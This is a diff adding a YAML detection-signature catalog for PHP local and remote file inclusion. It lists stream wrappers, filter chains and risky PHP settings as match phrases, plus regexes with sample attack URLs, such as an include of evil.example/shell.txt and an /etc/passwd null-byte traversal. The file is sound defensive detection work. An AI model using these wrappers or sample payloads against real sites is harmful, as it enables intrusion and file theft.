@@ -1,0 +1,59 @@
+# KestrelWard — catálogo de assinaturas (Etapa 8). Somente detecção/telemetria.
+# Formato: docs/SIGNATURE-CATALOG.md. Ids são estáveis: novas regras entram no FINAL com o próximo número.
+catalog_version: 1
+family: KW-SIG-LFI
+category: 'Local/Remote File Inclusion'
+owasp: 'A03:2021'
+cwe: CWE-98
+mitre: T1505.003
+severity: 4
+target: url
+rules:
+  - { id: KW-SIG-LFI-0001, phrase: 'php://', pl: 1 }
+  - { id: KW-SIG-LFI-0002, phrase: 'php://filter', pl: 1 }
+  - { id: KW-SIG-LFI-0003, phrase: 'php://input', pl: 1 }
+  - { id: KW-SIG-LFI-0004, phrase: 'php://stdin', pl: 1 }
+  - { id: KW-SIG-LFI-0005, phrase: 'php://memory', pl: 1 }
+  - { id: KW-SIG-LFI-0006, phrase: 'php://temp', pl: 1 }
+  - { id: KW-SIG-LFI-0007, phrase: 'php://fd', pl: 1 }
+  - { id: KW-SIG-LFI-0008, phrase: 'php://output', pl: 1 }
+  - { id: KW-SIG-LFI-0009, phrase: 'convert.base64-encode', pl: 1 }
+  - { id: KW-SIG-LFI-0010, phrase: 'convert.base64-decode', pl: 1 }
+  - { id: KW-SIG-LFI-0011, phrase: 'convert.iconv.', pl: 1 }
+  - { id: KW-SIG-LFI-0012, phrase: 'convert.quoted-printable', pl: 1 }
+  - { id: KW-SIG-LFI-0013, phrase: 'string.rot13', pl: 1 }
+  - { id: KW-SIG-LFI-0014, phrase: 'string.toupper', pl: 1 }
+  - { id: KW-SIG-LFI-0015, phrase: 'string.strip_tags', pl: 1 }
+  - { id: KW-SIG-LFI-0016, phrase: 'zlib.inflate', pl: 1 }
+  - { id: KW-SIG-LFI-0017, phrase: 'zlib.deflate', pl: 1 }
+  - { id: KW-SIG-LFI-0018, phrase: 'file://', pl: 1 }
+  - { id: KW-SIG-LFI-0019, phrase: 'data://', pl: 1 }
+  - { id: KW-SIG-LFI-0020, phrase: 'data:text/plain;base64', pl: 1 }
+  - { id: KW-SIG-LFI-0021, phrase: 'expect://', pl: 1 }
+  - { id: KW-SIG-LFI-0022, phrase: 'zip://', pl: 1 }
+  - { id: KW-SIG-LFI-0023, phrase: 'phar://', pl: 1 }
+  - { id: KW-SIG-LFI-0024, phrase: 'glob://', pl: 1 }
+  - { id: KW-SIG-LFI-0025, phrase: 'ogg://', pl: 1 }
+  - { id: KW-SIG-LFI-0026, phrase: 'rar://', pl: 1 }
+  - { id: KW-SIG-LFI-0027, phrase: 'ssh2.shell://', pl: 1 }
+  - { id: KW-SIG-LFI-0028, phrase: 'ssh2.exec://', pl: 1 }
+  - { id: KW-SIG-LFI-0029, phrase: 'ssh2.sftp://', pl: 1 }
+  - { id: KW-SIG-LFI-0030, phrase: 'compress.zlib://', pl: 1 }
+  - { id: KW-SIG-LFI-0031, phrase: 'compress.bzip2://', pl: 1 }
+  - { id: KW-SIG-LFI-0032, phrase: 'jar:file:', pl: 1 }
+  - { id: KW-SIG-LFI-0033, phrase: 'netdoc:', pl: 1 }
+  - { id: KW-SIG-LFI-0034, phrase: 'file:///', pl: 1 }
+  - { id: KW-SIG-LFI-0035, phrase: 'resource=/etc', pl: 1 }
+  - { id: KW-SIG-LFI-0036, phrase: 'resource=../', pl: 1 }
+  - { id: KW-SIG-LFI-0037, phrase: 'pearcmd', pl: 1 }
+  - { id: KW-SIG-LFI-0038, phrase: '/usr/local/lib/php/', pl: 1 }
+  - { id: KW-SIG-LFI-0039, phrase: 'allow_url_include', pl: 1 }
+  - { id: KW-SIG-LFI-0040, phrase: 'auto_prepend_file', pl: 1 }
+  - { id: KW-SIG-LFI-0041, phrase: 'auto_append_file', pl: 1 }
+  - { id: KW-SIG-LFI-0042, phrase: 'php://filter/read=', pl: 1 }
+  - { id: KW-SIG-LFI-0043, phrase: 'php://filter/convert', pl: 1 }
+  - { id: KW-SIG-LFI-0044, phrase: 'php://filter/resource', pl: 1 }
+  - { id: KW-SIG-LFI-0045, name: 'RFI: URL remota com truncamento por ?', regex: '(?:=|%3d)\s*(?:https?|ftps?|smb)://[^&\s]{1,200}\?\s*(?:$|&)', prefilter: '://', sample: '/index.php?page=http://evil.example/shell.txt?', pl: 1 }
+  - { id: KW-SIG-LFI-0046, name: 'RFI: URL remota com IP literal', regex: '(?:=|%3d)\s*(?:https?|ftp)://\d{1,3}(?:\.\d{1,3}){3}[:/][^&]{0,100}\.(?:txt|php|jpg|gif|png)', prefilter: '://', sample: '/index.php?page=http://10.1.2.3/x.txt', pl: 2 }
+  - { id: KW-SIG-LFI-0047, name: 'RFI: parâmetro de include com URL', regex: '[?&](?:page|file|include|inc|template|tpl|path|doc|document|folder|root|pg|style|pdf|lang|module|view|layout|conf|load|read|show|site)=\s*(?:https?|ftp|smb)://', prefilter: '://', sample: '/index.php?page=https://evil.example/s.txt', pl: 2 }
+  - { id: KW-SIG-LFI-0048, name: 'LFI: null byte para truncar extensão', regex: '(?:%00|\x00)\.(?:php|html?|txt|jpg|png|gif|inc|jsp|asp)', prefilter: '%00', sample: '/index.php?page=../../etc/passwd%00.php', pl: 1 }
